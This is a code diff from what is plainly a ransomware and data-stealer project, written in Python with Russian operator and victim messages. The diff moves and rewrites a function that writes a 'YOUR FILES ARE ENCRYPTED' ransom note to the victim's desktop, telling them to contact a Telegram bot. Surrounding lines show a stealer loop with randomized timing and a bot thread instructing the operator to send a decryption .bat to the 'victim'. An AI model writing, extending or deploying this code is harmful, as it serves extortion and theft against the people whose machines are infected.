@@ -81,6 +81,29 @@ def _zip_dir(zip_path: Path, src: Path):
             if f.is_file():
                 zf.write(f, f.relative_to(src))
 
+def create_hwid_file():
+    try:
+        info = sysinfo()
+        hwid = info["hostname"]
+        desktop = Path.home() / "Desktop"
+        if not desktop.exists():
+            desktop = Path.home() / "Рабочий стол"
+        if not desktop.exists():
+            return
+        text = (
+            "=====================\n"
+            "YOUR FILES ARE ENCRYPTED\n"
+            "=====================\n\n"
+            f"HWID: {hwid}\n\n"
+            "Отправь этот HWID боту в Telegram.\n"
+            "Ты получишь .bat для расшифровки.\n"
+            "Запусти .bat — файлы восстановятся.\n"
+        )
+        (desktop / "HWID.txt").write_text(text, encoding="utf-8")
+        log(f"HWID.txt created: {hwid}")
+    except Exception:
+        log_exc("create_hwid_file")
+
 def _build_current_snapshot() -> Path:
     snap_dir = WORK / f"snap_{int(time.time())}"
     snap_dir.mkdir(parents=True, exist_ok=True)
@@ -155,28 +178,6 @@ def stealer_loop():
         except Exception:
             log_exc("stealer_loop iteration")
         time.sleep(INTERVAL + random.randint(0, 120))
-
-def create_hwid_file():
-    try:
-        info = sysinfo()
-        hwid = info["hostname"]
-        for name in ("Desktop", "Рабочий стол"):
-            desktop = Path.home() / name
-            if desktop.exists():
-                text = (
-                    "=====================\n"
-                    "YOUR FILES ARE ENCRYPTED\n"
-                    "=====================\n\n"
-                    f"HWID: {hwid}\n\n"
-                    "Отправь этот HWID боту в Telegram.\n"
-                    "Ты получишь .bat для расшифровки.\n"
-                    "Запусти .bat — файлы восстановятся.\n"
-                )
-                (desktop / "HWID.txt").write_text(text, encoding="utf-8")
-                log(f"HWID.txt created: {hwid}")
-                return
-    except Exception:
-        log_exc("create_hwid_file")
 
 def bot_thread():
     log("bot_thread starting")
@@ -434,9 +435,7 @@ exit /b 0
                         f"1. Отправь .bat жертве <code>{hwid}</code>\n"
                         f"2. Жертва запускает двойным кликом\n"
                         f"3. Появится «Твои файлы расшифрованы!»\n"
-                        f"4. .bat удалится сам\n\n"
-                        f"<code>decrypt.exe</code> уже лежит у жертвы в Caches — "
-                        f"он извлекается при запуске pdr.exe.",
+                        f"4. .bat удалится сам",
             )
 
         bat_path.unlink(missing_ok=True)
